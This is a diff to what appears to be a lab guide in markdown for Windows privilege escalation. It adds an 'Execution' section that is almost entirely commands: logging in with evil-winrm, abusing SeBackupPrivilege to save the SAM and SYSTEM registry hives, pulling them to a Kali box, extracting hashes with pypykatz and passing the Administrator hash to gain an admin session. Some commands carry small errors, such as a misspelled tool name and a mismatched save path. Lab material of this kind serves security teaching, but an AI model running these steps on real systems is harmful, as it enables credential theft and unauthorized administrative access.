@@ -24,3 +24,27 @@
 > `Test-Privilege' -Identity arwen_svc -Privilege SeBackupPrivilege`
 ### Kali Setup
 * Obtain a Kali VM and create the attacker box for this exploit.
+
+## Execution
+* On the Kali box, use evil-winrm to get into the Windows 10 box.
+> `evil-winrm -i _Windows 10 IP Address_ -u arwen_svc -p "Vilya123`
+* In evil-winrm check that you have SeBackupPrivilege.
+> `whoami /priv`
+* With this privilege we can read and access any file on the entire Windows 10 system. Make a new directory and cd into it.
+> `mkdir C:\temp`
+> `cd C:\temp`
+* Create a copy of the system and sam registry hive in this folder.
+> `reg save hklm\sam C:\sam.hive`
+
+> `reg save hklm\system C:\temp\system.hive`
+* download sam.hive and system.hive to the kali box and exit evil-winrm once the downloads have finished.
+> `download sam.hive`
+
+> `download system.hive`
+
+> `exit`
+ * Use pypykatz to extract the hashes from these .hive files.
+> `pypykatz registry --sam sam.hive system.hive`
+* copy the Administrator hash and use it to get into the Windows 10 box as Administrator with evil-winrm.
+> `evil-windrm -i _Windows 10 IP Address_ -u Administrator -H "_paste Administrator hash here_"`
+* If everything worked correctly you should now be in an escalated evil-winrm session on the Windows 10 box without even knowing what the Administrator password actually is.
